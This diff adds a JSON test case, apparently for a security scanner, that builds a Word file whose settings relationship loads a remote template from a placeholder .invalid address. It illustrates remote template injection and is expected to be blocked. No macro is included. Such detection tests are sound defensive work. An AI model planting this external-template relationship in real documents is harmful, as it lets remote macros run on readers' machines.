@@ -1,0 +1,30 @@
+{
+  "id": "document-template-from-a-server",
+  "title": "Word document that loads its template from a server",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "docs",
+  "technique": "The document's settings name a template under a web address; Word fetches it on opening and runs its macros.",
+  "trigger": "Opening the document",
+  "incident": "Remote template injection",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1221/"
+  ],
+  "files": {
+    "README.md": "# brief\n\nThe brief is in `docs/brief.docx`.\n"
+  },
+  "notes": "The address is under a reserved top-level domain; no macro is in the case.",
+  "generated": [
+    {
+      "generator": "zip",
+      "path": "docs/brief.docx",
+      "params": {
+        "entries": {
+          "[Content_Types].xml": "<?xml version=\"1.0\"?><Types xmlns=\"http://schemas.openxmlformats.org/package/2006/content-types\"/>",
+          "word/document.xml": "<w:document><w:t>PAH-CANARY</w:t></w:document>",
+          "word/_rels/settings.xml.rels": "<?xml version=\"1.0\"?><Relationships xmlns=\"http://schemas.openxmlformats.org/package/2006/relationships\"><Relationship Id=\"rId1\" Type=\"http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate\" Target=\"https://files.tidy-tools.invalid/t.dotm\" TargetMode=\"External\"/></Relationships>"
+        }
+      }
+    }
+  ]
+}
